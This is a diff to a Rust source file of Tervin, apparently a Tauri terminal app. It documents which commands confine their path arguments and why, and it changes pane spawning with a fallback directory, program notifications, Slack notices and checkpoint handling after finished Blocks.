@@ -56,25 +56,45 @@
 //!   directory is confined. The repository git then finds by walking up from it may
 //!   still enclose the project, because that is also true of the default, and a
 //!   project opened at `repo/crates` has to keep reporting `repo`'s status.
-//! - [`git_diff`], [`git_apply_hunks`] and [`review_attribution`] — each takes an
+//! - [`git_identity`]: the same argument confined the same way, for the same reason:
+//!   `git config --get user.name` resolves against the repository it is run in, so a
+//!   directory outside the project would answer with a different checkout's identity.
+//! - [`git_diff`], [`git_apply_hunks`], [`review_attribution`] and [`review_deletions`] — each takes an
 //!   optional `root`, which is the working tree the question is about rather than a
 //!   file inside it. Review reads a Thread's own checkout through it, which is the
 //!   only way the surface says anything true while isolated worktrees are the default.
-//!   The `path` arguments beside it stay bounded by git, as below.
+//!   Git bounds a path to the repository, which can enclose the project. Review
+//!   also checks each `path` against the confined directory before asking for a diff.
+//!   `git_diff` and `review_attribution`, which only read, also take a checkout Tervin did
+//!   not cut where a Task and git's own worktree list both name it ([`review_read_root`]).
+//!   `git_apply_hunks` rebuilds the patch from that diff for the selected hunks.
+//!
+//! - [`git_resolve_conflict`], [`git_operation_continue`], [`git_operation_abort`],
+//!   [`git_stash_apply`], [`git_stash_pop`], [`git_rebase_plan`], [`git_rebase_run`],
+//!   [`checkpoint_list`], [`checkpoint_restore`], [`git_blame_with_agent`] and
+//!   [`proofmesh_reach`]: their `root` is
+//!   exactly one of the checkouts `crate::review_git` lists. The `path` of the first is one git
+//!   lists as unmerged there, and of the last one HEAD holds, so neither reaches a file
+//!   outside it.
+//! - [`circuit_breaker_session`] and [`circuit_breaker_verb`]: their `root` is one of those
+//!   checkouts too, or absent for the project, which must still be the `project` the window drew.
+//!
+//! [`checkpoint_blocks`] takes no path: its `thread_id` names a store under Tervin's data
+//! directory, and an id that is not plain letters, digits, `-` and `_` names none.
 //!
 //! The second root exists because a Thread's edits are outside the project on
 //! purpose — [`place_thread`] checks each one out under
 //! `tervin_core::paths::worktrees_dir()`, so a confinement that knew only the project
 //! root would refuse every question about the work agents are actually doing. What is
-//! accepted is what `AppState::worktrees` holds: a checkout this process created and
+//! accepted is what `AppState::worktrees` holds: a checkout Tervin created and
 //! has not removed. The registry is the check, never the shape of the path.
 //!
-//! That registry is also the limit on what Review can be pointed at. A worktree kept
-//! because it held uncommitted work outlives the process that made it, and after a
-//! restart it is on disk, listed by [`thread_worktrees`], and in no registry — so it
-//! is named there and not readable here. Accepting it on the strength of its branch
-//! prefix would make the shape of a path the check, which is the thing this boundary
-//! exists to not do.
+//! That registry is also the limit on what Review can be pointed at. A kept worktree
+//! outlives the process that made it, so [`thread_worktrees`] takes it back after a
+//! restart (#851), on Tervin's own record of the Thread or the Task it was cut for and
+//! git's answer that it is still this project's. One with no such record is named there
+//! and not readable here: accepting it on the strength of its branch prefix would make
+//! the shape of a path the check, which is the thing this boundary exists to not do.
 //!
 //! The remaining git commands — [`git_stage`], [`git_unstage`], [`git_branches`],
 //! [`git_log`] — still resolve against `AppState::project_root` alone. That is a limit
@@ -84,11 +104,9 @@
 //! *Bounded by something other than a check here*, which is why adding one would be
 //! duplication that later reads as the only protection:
 //!
-//! - [`git_diff`], [`git_stage`], [`git_unstage`], [`git_apply_hunks`] — every `path`
+//! - [`git_stage`], [`git_unstage`] — every `path`
 //!   is a git pathspec run with the repository root as the working directory, and
 //!   git exits 128 with "is outside repository" for `../x` and for `/etc/x` alike.
-//!   `git_apply_hunks` never applies a caller-supplied patch either: the patch is
-//!   rebuilt from git's own diff output for the hunks that were selected.
 //! - [`path_complete`] — `relative_to` is a string prefix filter over an in-memory
 //!   snapshot whose entries are paths *relative to* the project root, produced by the
 //!   index walk. The command touches the filesystem not at all, so the index root is
@@ -106,6 +124,16 @@
 //! - [`workflow_export`] and [`notebook_export`] — their `path` is the same handle under
 //!   the same rule, matched against the listing and never joined. Their `destination` is
 //!   the other half and is unconfined; it is argued for below.
+//! - [`workspace_layout_read`] — `path` is matched against the layouts the request's own
+//!   discovery listed, and never joined. Nothing is opened at all: the text returned is
+//!   the text that discovery read, through a handle with no link followed below
+//!   `.tervin/`, and hashed into the digest consent is checked against (spec 051).
+//! - [`workspace_layout_dirs`] — each of `dirs` is refused without touching the disk when
+//!   it is absolute, empty, holds a NUL or is past 4096 bytes; otherwise it is joined onto
+//!   the project root, canonicalised, and answered as resolved only inside the canonical
+//!   root, else named as outside with where it led. It reads no file. The shell a layout
+//!   opens is started later, by path, so this is the last check before it starts and not
+//!   containment through it.
 //! - [`notebook_save`] — the one path here that cannot be matched against a listing,
 //!   because a notebook saved for the first time is in none. So it is checked
 //!   syntactically instead, by [`notebook_file`]: first component `notebooks`, at most
@@ -120,10 +148,18 @@
 //!   it, and this is the boundary that keeps "never send anything the user did not
 //!   attach" true.
 //!
+//! - [`rules_project_answer`] — `root` is a project the window showed the policy file of. Only
+//!   `<root>/.tervin/policy.yaml` is read, whole and with no link followed
+//!   (`workspace_dir::policy`); an approval needs its digest, which only that read gives, and
+//!   the main window and Touch ID. Rules it puts in force speak only inside `root`.
+//!
 //! *Reaches no filesystem*, so there is nothing to confine and a check would be
 //! theatre:
 //!
-//! - [`rules_evaluate`] — `cwd` is classified as a string and recorded in the audit.
+//! - [`rules_evaluate`] — `cwd` is classified as a string and recorded in the audit; `pane`
+//!   only looks up the place the host already records for that pane.
+//! - [`rules_preview`] — `cwd` is put to the rules as [`rules_evaluate`] puts it and recorded
+//!   nowhere; the engine canonicalises it to place it among project roots and opens nothing.
 //! - [`command_inspect`] — the same string, handed to the same classifier, which reads
 //!   it to describe a side effect and never opens it.
 //! - [`connection_launch_spec`] — `cwd` is copied into the returned spec, which is
@@ -132,10 +168,6 @@
 //!   in the settings table and, on the way back out, copied into a launch spec
 //!   exactly as above. It is refused outright for the kinds that would ignore it,
 //!   which is a check about honesty rather than about containment.
-//! - [`remote_integration_plan`] — its `destination` is not a path: it is `Ssh` or
-//!   `Container`, which decides whether the far side's shell starts as a login shell.
-//!   It is named here because the audit scans parameters by name and `destination` is
-//!   now one of them, which is the price of catching an export that took only one.
 //! - [`pty_attach`] — `cwd` is what the pane's new `BlockBuilder` records as the
 //!   directory its Blocks ran in, and whose last component becomes the project label.
 //!   Nothing is opened and nothing is joined onto it. The shell being taken over chose
@@ -154,12 +186,16 @@
 //! - [`recent_directories`] — takes a query, not a path. It does stat the paths it
 //!   returns, to mark the ones that are gone, but those came from the shell hook
 //!   recording directories the user was actually in.
+//! - [`unknot_reach`] — `path` is a node name in Unknot's graph, never opened here. It is
+//!   made relative to the project or one of its Thread worktrees, refused with `..`, and
+//!   handed to `unknot` after `--`, so it cannot be read as a flag either.
 //!
 //! *Deliberately unconfined*, because a check would remove the feature rather than
 //! protect it:
 //!
 //! - [`pty_spawn`] — a terminal that can only open a shell inside one directory is
-//!   not a terminal.
+//!   not a terminal. `fallback_cwd` is where that shell opens when `cwd` has gone, and is
+//!   the same choice: it is used for a shell only, never for a program.
 //! - [`thread_start`] — `cwd` is where the agent works, and the user chooses it. What
 //!   the agent does once it is there is gated by Tervin Rules, which is the control
 //!   that exists for this; a confined `cwd` would suggest a second one that does not.
@@ -211,29 +247,12 @@
 //! - [`theme_import`] — the file the user chose in the open dialog, which is anywhere
 //!   they keep files; confining it to the project would leave a theme importable only
 //!   from inside a checkout. What comes back is not the file: the text is returned only
-//!   if it parses as a theme document, so a path that is not one yields an error naming
-//!   it rather than its contents. That is the bound, and it is narrower than a check on
+//!   if it parses as a theme document, a Ghostty theme of colours alone or an iTerm2
+//!   colour scheme, so a path that is not one yields an error naming it rather than its
+//!   contents. That is the bound, and it is narrower than a check on
 //!   the path would be — see [`read_theme_file`]. Its sibling [`theme_export`] takes no
 //!   path at all: the directory is Tervin's own and the file name is the theme's id,
 //!   which must be a file name before anything is written.
-//! - [`theme_import_terminal`] — the same dialog and the same bound one format over:
-//!   the file is read by `session_manager::palette::read_terminal_file`, which is
-//!   size-capped and answers with sixteen `#rrggbb` strings or a refusal sentence.
-//!   No byte of the file itself ever crosses back.
-//! - [`zellij_layout_import`] — the same dialog again, one format further out: a zellij
-//!   KDL layout, read by `session_manager::zellij_layout::import`, which is size-capped
-//!   and answers with a pane tree or a refusal sentence. What comes back is what the
-//!   parser understood — tab names, directories, fractions, and the command line each
-//!   pane would have run — rather than the file, and pointed at something that is not a
-//!   layout it answers with the parser's complaint and the line it stopped at. That is
-//!   the one place a fragment of an arbitrary file could surface, and it is the parser's
-//!   own message about the byte it could not read rather than the byte itself.
-//! - [`theme_image`] — the image the user chose for palette generation, read whole and
-//!   returned whole, which is why this one carries its own bounds where the two above
-//!   lean on a parse: the extension has to be one the webview can decode and the size
-//!   is capped at `MAX_THEME_IMAGE`. The webview it returns to could not read the
-//!   path itself — that is the point of the command — and what it does with the bytes
-//!   is draw them on a canvas it already owns.
 //! - [`workflow_export`] and [`notebook_export`] — `destination` is where the user chose
 //!   to put a file in the save dialog, which is anywhere they keep files; an export that
 //!   could only write inside the project is not an export. Unlike [`theme_import`] this
@@ -255,13 +274,13 @@
 //!   [`save_scrollback`] is: a decision only a `#[tauri::command]` could reach is one no
 //!   test can drive.
 
-use crate::onboarding;
+use crate::recorder::audit_row;
 use crate::state::{AppState, PaneState, ThreadRuntime, ThreadWorktree};
 use agent_runtime::runtime::{Attachment, LaunchConfig};
 use agent_runtime::{AgentProfile, ImportCandidate, ProfileConfig};
 use block_engine::{
-    BlockBuilder, BlockEvent, BlockFilter, BlockStatus, BlockSummary, NestedKind, PaneIntegration,
-    PromptFilter,
+    AuditRecord, BlockBuilder, BlockEvent, BlockFilter, BlockStatus, BlockSummary, NestedKind,
+    PaneIntegration, PromptFilter,
 };
 use git_service::{DiffMode, FileDiff, RepoStatus};
 use rules_engine::{
@@ -269,7 +288,7 @@ use rules_engine::{
 };
 use serde::{Deserialize, Serialize};
 use shell_integration::{HelpParsing, IntegrationStatus, Shell, ShellAliases};
-use std::path::{Path, PathBuf};
+use std::path::{Component, Path, PathBuf};
 use std::sync::atomic::{AtomicBool, Ordering};
 use std::sync::Arc;
 use tauri::ipc::{Channel, InvokeResponseBody};
@@ -286,7 +305,7 @@ pub struct CommandError {
 }
 
 impl CommandError {
-    fn new(code: &str, message: impl std::fmt::Display) -> Self {
+    pub(crate) fn new(code: &str, message: impl std::fmt::Display) -> Self {
         Self {
             code: code.to_string(),
             message: message.to_string(),
@@ -300,10 +319,14 @@ impl<E: std::fmt::Display> From<E> for CommandError {
     }
 }
 
-type Result<T> = std::result::Result<T, CommandError>;
+pub(crate) type Result<T> = std::result::Result<T, CommandError>;
 
 /// Run blocking work off the async runtime.
-async fn blocking<T, F>(f: F) -> Result<T>
+///
+/// `pub(crate)` since phase 3: `work.rs` is a second file of `#[tauri::command]`s and
+/// every one of them is database work. A second copy of this helper there would be a
+/// second answer to the question the module header above opens with.
+pub(crate) async fn blocking<T, F>(f: F) -> Result<T>
 where
     F: FnOnce() -> Result<T> + Send + 'static,
     T: Send + 'static,
@@ -319,6 +342,11 @@ where
 #[derive(Debug, Deserialize)]
 pub struct SpawnRequest {
     pub cwd: Option<String>,
+    /// Where a shell starts instead when `cwd` has gone. Sent only for a pane that took its
+    /// directory from the pane it was opened beside; without it a missing `cwd` is left to
+    /// the pseudo-terminal, which starts the child in `$HOME`.
+    #[serde(default)]
+    pub fallback_cwd: Option<String>,
     pub cols: u16,
     pub rows: u16,
     /// Run this instead of the user's shell — the Tier 3 agent path.
@@ -341,6 +369,8 @@ pub struct SpawnResponse {
     /// Why integration is unavailable, when it is. Surfaced rather than leaving
     /// an empty Blocks list unexplained.
     pub integration_note: Option<String>,
+    /// Whether the shell was started in `fallback_cwd`, because `cwd` was not there.
+    pub fell_back: bool,
 }
 
 /// Open a terminal pane and start streaming its output.
@@ -348,14 +378,12 @@ pub struct SpawnResponse {
 pub async fn pty_spawn(
     state: State<'_, Arc<AppState>>,
     app: AppHandle,
+    webview: tauri::Webview,
     request: SpawnRequest,
     on_output: Channel<InvokeResponseBody>,
 ) -> Result<SpawnResponse> {
     let pane_id = PaneId::new();
-    let cwd = request
-        .cwd
-        .clone()
-        .unwrap_or_else(|| state.project_root().display().to_string());
+    let (cwd, fell_back) = spawn_directory(&request, &state.project_root());
 
     let mut config = match &request.program {
         Some(program) => PtyConfig::command(
@@ -369,6 +397,10 @@ pub async fn pty_spawn(
     config.cols = request.cols.max(1);
     config.rows = request.rows.max(1);
     config.env = request.env.clone();
+    // After the request's own pairs, so a profile cannot point an agent at another binary (#560).
+    config
+        .env
+        .extend(crate::ctl::discovery::pane_env(pane_id.as_str()));
 
     // Shell integration, injected rather than requested.
     //
@@ -418,7 +450,7 @@ pub async fn pty_spawn(
             config.env.extend(injection.env);
         }
     } else if let Some(program) = &request.program {
-        // A managed command — `ssh`, tmux, a serial line, an agent CLI — is not
+        // A managed command, `ssh` or tmux or an agent CLI, is not
         // Tervin's to reconfigure, so nothing was injected and no hook is claimed.
         // What that costs is not knowable from here: `ssh` reaches a shell whose rc
         // files Tervin has never seen, and the far side either loads a hook or does
@@ -442,9 +474,7 @@ pub async fn pty_spawn(
     builder.set_thread(request.thread_id.clone().map(ThreadId::from_external));
     // A pane opened *as* a handoff has no local shell to bracket anything, so the
     // only statement of where its prompt is comes from the command it was started
-    // with. Without this an SSH pane could never reach `unreported`, and the app's
-    // own connect path was the one route that was never offered the remote install —
-    // the user had to know to open a local pane and retype `ssh host` by hand.
+    // with. Without this an SSH pane could never reach `unreported`.
     //
     // Only where Tervin injected nothing. A pane that got the hook is reporting, and
     // a `zsh` profile launched by name would otherwise be read as a subshell handoff
@@ -458,12 +488,10 @@ pub async fn pty_spawn(
             .and_then(|s| s.to_str())
             .map(String::from),
     );
-    // The trigger set in force at the moment this pane opened. Later edits reach it
-    // through `AppState::save_triggers`, which pushes the new set into every open pane
-    // rather than leaving each one with whatever was compiled when it started.
-    builder.set_triggers(Arc::clone(&state.triggers().compiled));
-
-    state.panes.write().insert(
+    // Later edits of the trigger set reach this pane through `AppState::save_triggers`,
+    // which pushes the new set into every open one rather than leaving each with whatever
+    // was compiled when it started.
+    state.open_pane(
         pane_id.clone(),
         PaneState {
             builder,
@@ -471,6 +499,7 @@ pub async fn pty_spawn(
             title: None,
             exited: false,
             supervisor_lost: None,
+            window: webview.label().to_string(),
         },
     );
 
@@ -493,7 +522,36 @@ pub async fn pty_spawn(
         shell,
         integration_installed: integration_active,
         integration_note,
+        fell_back,
     })
+}
+
+/// The directory a pane is started in, and whether that is the request's fallback.
+///
+/// `portable_pty` drops a directory that is not there and starts the child in `$HOME`, with no
+/// error and nothing said (spec 051 T007), so the question it asks is asked here first.
+///
+/// - Only a shell. A program acts where it is started: an agent asked for a worktree that has
+///   gone must not run in the person's own checkout.
+/// - Only absolute paths. The daemon has a working directory of its own, so a relative one
+///   can be there for this process and not for the one that spawns.
+/// - Only a fallback that can be entered, which looking at its `.` asks: `is_dir` on a
+///   directory without search permission is true, and the spawn would then fail outright.
+///
+/// A sample and not a hold: a directory removed between this and the spawn still lands the
+/// shell in `$HOME` unsaid.
+pub fn spawn_directory(request: &SpawnRequest, root: &Path) -> (String, bool) {
+    let Some(cwd) = &request.cwd else {
+        return (root.display().to_string(), false);
+    };
+    let gone =
+        request.program.is_none() && Path::new(cwd).is_absolute() && !Path::new(cwd).is_dir();
+    match request.fallback_cwd.as_deref().filter(|_| gone) {
+        Some(to) if Path::new(to).is_absolute() && Path::new(to).join(".").is_dir() => {
+            (to.to_string(), true)
+        }
+        _ => (cwd.clone(), false),
+    }
 }
 
 /// Where a pane's events go: the renderer, the Block engine, and the window.
@@ -554,6 +612,22 @@ fn pane_sink(
                 );
             }
 
+            // A program stating its own status, OSC 7501, read here for the reasons
+            // progress is: before the Block engine because a full-screen agent is
+            // who reports one, live only by position, JSON because it is a parsed
+            // signal. At most the last report and a prompt that began after it.
+            for change in
+                terminal_core::program_status_changes(chunk.signals.iter().map(|s| &s.signal))
+            {
+                let _ = app.emit(
+                    "pane://program-status",
+                    serde_json::json!({
+                        "paneId": chunk.pane_id.as_str(),
+                        "change": change,
+                    }),
+                );
+            }
+
             // `133;B` is deliberately *not* announced here. It says the shell has drawn
             // a prompt and is reading, and what the UI wants from it is a column — which
             // only means anything at the point in the byte stream where the marker sits.
@@ -605,7 +679,13 @@ fn pane_sink(
             state.set_secure_input(&pane_id, false);
             // The Threads stay on disk — the conversation happened. Only the live
             // session mapping goes, so a new agent in a reused pane id starts clean.
-            state.pane_agents.forget_pane(&pane_id);
+            for thread_id in state.pane_agents.forget_pane(&pane_id) {
+                let update = state.agent_blocks.turn_ended(&thread_id);
+                if !update.abandoned.is_empty() {
+                    crate::agent_blocks::apply(&state.store, &state.blocks, &app, update);
+                }
+            }
+            state.blocks.events.pane_exited(pane_id.as_str(), exit_code);
             let _ = app.emit(
                 "pane://exited",
                 serde_json::json!({ "paneId": pane_id.as_str(), "exitCode": exit_code }),
@@ -666,6 +746,7 @@ pub struct AttachResponse {
 pub async fn pty_attach(
     state: State<'_, Arc<AppState>>,
     app: AppHandle,
+    webview: tauri::Webview,
     pane_id: String,
     cwd: Option<String>,
     on_output: Channel<InvokeResponseBody>,
@@ -691,8 +772,7 @@ pub async fn pty_attach(
             .and_then(|s| s.to_str())
             .map(String::from),
     );
-    builder.set_triggers(Arc::clone(&state.triggers().compiled));
-    state.panes.write().insert(
+    state.open_pane(
         id.clone(),
         PaneState {
             builder,
@@ -707,6 +787,7 @@ pub async fn pty_attach(
             // than by clearing a field, because everything else about the pane — the
             // builder, its spill directory — is new here too.
             supervisor_lost: None,
+            window: webview.label().to_string(),
         },
     );
 
@@ -1065,17 +1146,41 @@ fn notify_long_command(
     block: &block_engine::Block,
     prefs: crate::macos::notify::NotificationPrefs,
 ) {
-    let Some(window) = app.get_webview_window(MAIN_WINDOW) else {
+    if app.get_webview_window(MAIN_WINDOW).is_none() {
         // macOS keeps an application running with no window open. There is nothing for
         // the user to have been looking away from, and nothing that separates a command
         // they walked away from from one they closed the window on.
         return;
-    };
-    // A window that cannot answer is read as focused, which is the direction that stays
-    // quiet. The other default would post a banner for every command on a build where
-    // `is_focused` never answers, and an unwanted notification is not undone by the next
-    // one being correct.
-    let focused = window.is_focused().unwrap_or(true);
+    }
+    // Every window, the quick terminal's included: a command watched to its end there was
+    // watched. A window that cannot answer is read as focused, which is the direction that
+    // stays quiet. The other default would post a banner for every command on a build
+    // where `is_focused` never answers, and an unwanted notification is not undone by the
+    // next one being correct.
+    let focused = crate::window::in_front(
+        app.webview_windows()
+            .values()
+            .map(|window| window.is_focused().ok()),
+    );
+    // Slack's cell follows the desktop's rule for what counts as a long command finished
+    // out of sight, and is read inside.
+    if crate::macos::notify::should_notify_long_command(
+        block.duration_ms,
+        focused,
+        crate::macos::notify::NotificationPrefs {
+            long_command: true,
+            ..prefs
+        },
+    ) {
+        crate::connect::notify(
+            crate::connect::Event::LongCommand,
+            crate::connect::Context {
+                thread_id: block.thread_id.as_ref().map(|t| t.as_str().to_string()),
+                command: Some(first_line(&block.command)),
+                ..Default::default()
+            },
+        );
+    }
     if !crate::macos::notify::should_notify_long_command(block.duration_ms, focused, prefs) {
         return;
     }
@@ -1121,12 +1226,34 @@ fn notify_long_command(
 /// `task_title` is what a person recognises the Thread by. It is passed in rather than
 /// read here because the two callers already hold it at different costs: one has it in
 /// hand, the other has to ask the database.
+/// Run `job` on the blocking pool and wait for it, naming it if it panicked: the event loop
+/// goes on to the next event either way, and a panic said nowhere else is lost (#502).
+async fn off_the_loop(what: &str, job: impl FnOnce() + Send + 'static) {
+    if let Err(e) = tokio::task::spawn_blocking(job).await {
+        tracing::error!("{what} failed: {e}");
+    }
+}
+
 fn notify_thread_end(
     thread_id: &ThreadId,
     state: tervin_core::ThreadState,
     task_title: Option<&str>,
     prefs: crate::macos::notify::NotificationPrefs,
 ) {
+    // Slack's cells are read inside, and a state that is not an end raises nothing.
+    if let Some(event) = crate::connect::thread_event(state) {
+        crate::connect::notify(
+            event,
+            crate::connect::Context {
+                thread_id: Some(thread_id.as_str().to_string()),
+                thread_title: task_title
+                    .map(str::trim)
+                    .filter(|t| !t.is_empty())
+                    .map(first_line),
+                ..Default::default()
+            },
+        );
+    }
     // Both halves of "should this be said" — the switch and the terminal-state check —
     // are inside `should_notify_thread_end`, so a caller cannot satisfy one and forget
     // the other.
@@ -1154,17 +1281,114 @@ fn notify_thread_end(
     });
 }
 
+/// Where every open pane of the calling window sits, sent whenever that changes (#151).
+///
+/// The whole list each time, so a closed pane leaves it and no attach path has to carry a
+/// place of its own. Kept per window (#330), so one window's list does not replace
+/// another's. Its one reader is [`notify_program`].
+#[tauri::command]
+pub fn pane_places(
+    state: State<'_, Arc<AppState>>,
+    window: tauri::Window,
+    places: Vec<crate::macos::notify::program::Place>,
+) {
+    state
+        .pane_places
+        .lock()
+        .insert(window.label().to_string(), places);
+}
+
+/// Raise a program's notification as a banner, when the person switched that on.
+///
+/// The rule is [`crate::macos::notify::program::should_notify_program`] and the banner
+/// is [`crate::macos::notify::program::banner`]; this only gathers what they read. The
+/// map is locked across the decision and the record so that two notifications from one
+/// pane arriving together cannot both pass the ten-second check.
+fn notify_program(state: &AppState, app: &AppHandle, pane_id: &PaneId, title: &str, body: &str) {
+    use crate::macos::notify::{self, program};
+    if app.get_webview_window(MAIN_WINDOW).is_none() {
+        // No window means nothing a click could bring forward, and nothing to have been
+        // looking away from: `notify_long_command`'s reason.
+        return;
+    }
+    // Every window, as `notify_long_command` asks it: a program notifying from the
+    // quick terminal while it is being looked at is being looked at.
+    let focused = crate::window::in_front(
+        app.webview_windows()
+            .values()
+            .map(|window| window.is_focused().ok()),
+    );
+    let mut last = state.program_banners.lock();
+    let since = last.get(pane_id).map(|at| at.elapsed());
+    if !program::should_notify_program(state.notification_prefs(), focused, since) {
+        return;
+    }
+    last.insert(pane_id.clone(), std::time::Instant::now());
+    drop(last);
+    let place = {
+        let places = state.pane_places.lock();
+        places
+            .values()
+            .flatten()
+            .find(|p| p.pane_id == pane_id.as_str())
+            .cloned()
+    };
+    let _ = notify::post(&program::banner(
+        pane_id.as_str(),
+        place.as_ref(),
+        title,
+        body,
+    ));
+}
+
+/// A notice a pane asked for, by OSC 9, 99 or 777 or by `tervin ctl notify` (#558): one path,
+/// so the person's switches decide both.
+///
+/// Always forwarded for the UI to show in its own notice rail. Raised as a system notification
+/// only when the person turned on the switch for it: a process asking for one is not the same as
+/// the person wanting one, and the sequence can arrive from a remote host. `notify_program`
+/// decides.
+pub(crate) fn raise_program_notice(
+    state: &Arc<AppState>,
+    app: &AppHandle,
+    pane_id: PaneId,
+    title: String,
+    body: String,
+) {
+    // Noted for the menu bar extra first, because the emit below is one of the events it
+    // rebuilds on (spec 050).
+    crate::macos::menu_bar::note_program_notification(state, &pane_id, &title, &body);
+    // To the pane's own window (#330): a notice in every window would say a pane is there that
+    // is not.
+    let _ = app.emit_to(
+        crate::window::owner_of(state, &pane_id),
+        "pane://notification",
+        serde_json::json!({
+            "paneId": pane_id.as_str(),
+            "title": title,
+            "body": body,
+        }),
+    );
+    // Off the caller's thread, for `notify_long_command`'s reason: the prefs are a database
+    // read and `is_focused` waits on the main thread.
+    let state = state.clone();
+    let app = app.clone();
+    std::thread::spawn(move || notify_program(&state, &app, &pane_id, &title, &body));
+}
+
 /// Persist finished Blocks and forward Block activity to the UI.
 fn handle_block_events(state: &Arc<AppState>, app: &AppHandle, events: Vec<BlockEvent>) {
     for event in events {
         match event {
             BlockEvent::Started(block) => {
-                let _ = app.emit("block://started", &block);
+                state.blocks.started(&block);
+                let _ = app.emit("block://started", BlockSummary::from(&block));
             }
             BlockEvent::Progress {
                 block_id,
                 total_bytes,
             } => {
+                state.blocks.progress(&block_id, total_bytes);
                 // Progress is high-frequency; the UI throttles its own redraw.
                 let _ = app.emit(
                     "block://progress",
@@ -1172,8 +1396,12 @@ fn handle_block_events(state: &Arc<AppState>, app: &AppHandle, events: Vec<Block
                 );
             }
             BlockEvent::Finished(block) => {
+                // Before the write, so `ctl wait-block` hears the end without waiting on disk.
+                state.blocks.finished(&block);
+                let restores = crate::checkpoints::restores();
                 // Writing is blocking; keep it off the PTY pump thread's caller.
                 let store = state.store.clone();
+                let host = state.clone();
                 let app = app.clone();
                 let to_emit = block.clone();
                 // Taken here rather than inside the thread, so it happens in the
@@ -1181,15 +1409,19 @@ fn handle_block_events(state: &Arc<AppState>, app: &AppHandle, events: Vec<Block
                 // ever produce was pushed before this event, and taking on a thread
                 // could run after the next command's matches had started queueing.
                 let captures = state.captures.take(&block.id);
-                // Not taken here, unlike the captures above: an origin is spent by
-                // `record_block` and only if a row is actually written, so what crosses
-                // into the thread is the queue rather than an answer read out of it. The
-                // queue is keyed by what was dispatched and not by this Block's id, and
-                // taking early would spend it on a Block whose `upsert` then failed.
-                let origins = state.origins.clone();
+                // Reserved here, in the order the shell finished its Blocks, and not on the
+                // thread below: two of those race, and the later Block could take the older
+                // dispatch of the same line (#306). Settled on that thread, which may wait for
+                // a write still under way (#586). A claim spent on a Block whose upsert then
+                // fails was still that Block's dispatch.
+                let reserved = block.ended_at.and_then(|_| state.origins.reserve(&block));
+                let origins = Arc::clone(&state.origins);
                 std::thread::spawn(move || {
                     match store.upsert_block(&block) {
                         Ok(()) => {
+                            // After the Block is on disk, so a write slow to settle delays
+                            // only its Run.
+                            let claimed = origins.settle(reserved, &block);
                             // The ledger row, after the Block it points at is on disk and
                             // before anything is announced. The order matters in one
                             // direction only: a Run naming a Block that was never written
@@ -1201,7 +1433,9 @@ fn handle_block_events(state: &Arc<AppState>, app: &AppHandle, events: Vec<Block
                             // thread with nobody to return to. It is logged at `warn`
                             // rather than `debug` because a ledger that silently stopped
                             // recording is the one failure this feature cannot tolerate.
-                            if let Err(e) = crate::ledger::record_block(&store, &origins, &block) {
+                            if let Err(e) =
+                                crate::ledger::record_claimed_block(&store, claimed, &block)
+                            {
                                 tracing::warn!(
                                     "block {} ran but could not be recorded in the ledger: {e}",
                                     block.id
@@ -1222,9 +1456,14 @@ fn handle_block_events(state: &Arc<AppState>, app: &AppHandle, events: Vec<Block
                             // The captures go with it. There is nothing to anchor them
                             // to, and the Block itself is the thing that was lost.
                             tracing::warn!("could not persist block {}: {e}", block.id);
+                            // Its dispatch still, spent, and not left reserved for ever.
+                            let _ = origins.settle(reserved, &block);
                         }
                     }
-                    let _ = app.emit("block://finished", &to_emit);
+                    let _ = app.emit("block://finished", BlockSummary::from(&to_emit));
+                    if to_emit.ended_at.is_some() && to_emit.status != BlockStatus::Unknown {
+                        crate::checkpoints::after_block(&host, &app, &to_emit, restores);
+                    }
                     // After the emit, not before: the tab strip's own marker is the
                     // thing the user sees when they do come back, and it should not wait
                     // on a round trip to Notification Center to appear.
@@ -1268,26 +1507,60 @@ fn handle_block_events(state: &Arc<AppState>, app: &AppHandle, events: Vec<Block
                     let observation = state.pane_agents.observe(&activity, &pane_id, &state.store);
 
                     if let Some(thread) = &observation.thread {
-                        if let Err(e) = state.store.upsert_thread(thread) {
-                            tracing::warn!("could not persist observed thread: {e}");
+                        match state.store.upsert_thread(thread) {
+                            // Forgotten while its agent runs on: not drawn back either (#130).
+                            Err(block_engine::StoreError::Forgotten(_)) => {}
+                            Err(e) => {
+                                tracing::warn!("could not persist observed thread: {e}");
+                                let _ = app.emit("thread://observed", thread);
+                            }
+                            Ok(()) => {
+                                let _ = app.emit("thread://observed", thread);
+                            }
                         }
-                        let _ = app.emit("thread://observed", thread);
                     }
                     for event in &observation.events {
-                        if let Err(e) = state.store.append_event(event, None) {
-                            tracing::warn!("could not persist observed event: {e}");
+                        match state.store.append_event(event, None) {
+                            Err(block_engine::StoreError::Forgotten(_)) => {}
+                            Err(e) => {
+                                tracing::warn!("could not persist observed event: {e}");
+                                let _ = app.emit("thread://event", event);
+                                tell_unstored(&app, event);
+                            }
+                            Ok(()) => {
+                                let _ = app.emit("thread://event", event);
+                            }
                         }
-                        let _ = app.emit("thread://event", event);
 
                         // A session someone ran themselves gets Blocks too. Its commands
                         // come from the transcript, so they arrive as `tool.requested`
                         // rather than `command.started` — the bridge ignores what it does
                         // not recognise, which keeps this a single code path.
                         if let Some(thread_id) = &event.thread_id {
+                            let restores = crate::checkpoints::restores();
                             let update = state.agent_blocks.observe(thread_id, event);
-                            if update.started.is_some() || update.finished.is_some() {
-                                crate::agent_blocks::apply(&state.store, &app, update);
+                            if update.started.is_some()
+                                || update.finished.is_some()
+                                || !update.abandoned.is_empty()
+                            {
+                                let finished = crate::agent_blocks::apply(
+                                    &state.store,
+                                    &state.blocks,
+                                    &app,
+                                    update,
+                                );
+                                if let Some(block) = finished {
+                                    crate::checkpoints::after_block(&state, &app, &block, restores);
+                                }
                             }
+                        }
+                    }
+                    // The turn's end is not an event here: a call it left open has no
+                    // result coming, and is closed with no Run (#303).
+                    if let Some((thread_id, tervin_core::ThreadState::Idle)) = &observation.state {
+                        let update = state.agent_blocks.turn_ended(thread_id);
+                        if !update.abandoned.is_empty() {
+                            crate::agent_blocks::apply(&state.store, &state.blocks, &app, update);
                         }
                     }
                     if let Some((thread_id, thread_state)) = &observation.state {
@@ -1346,17 +1619,7 @@ fn handle_block_events(state: &Arc<AppState>, app: &AppHandle, events: Vec<Block
                 title,
                 body,
             } => {
-                // Forwarded for the UI to show in its own notice rail. Not raised as a
-                // system notification: a process asking for one is not the same as the
-                // person wanting one, and OSC 777 can arrive from a remote host.
-                let _ = app.emit(
-                    "pane://notification",
-                    serde_json::json!({
-                        "paneId": pane_id.as_str(),
-                        "title": title,
-                        "body": body,
-                    }),
-                );
+                raise_program_notice(state, app, pane_id, title, body);
             }
 
             BlockEvent::ClipboardRequested {
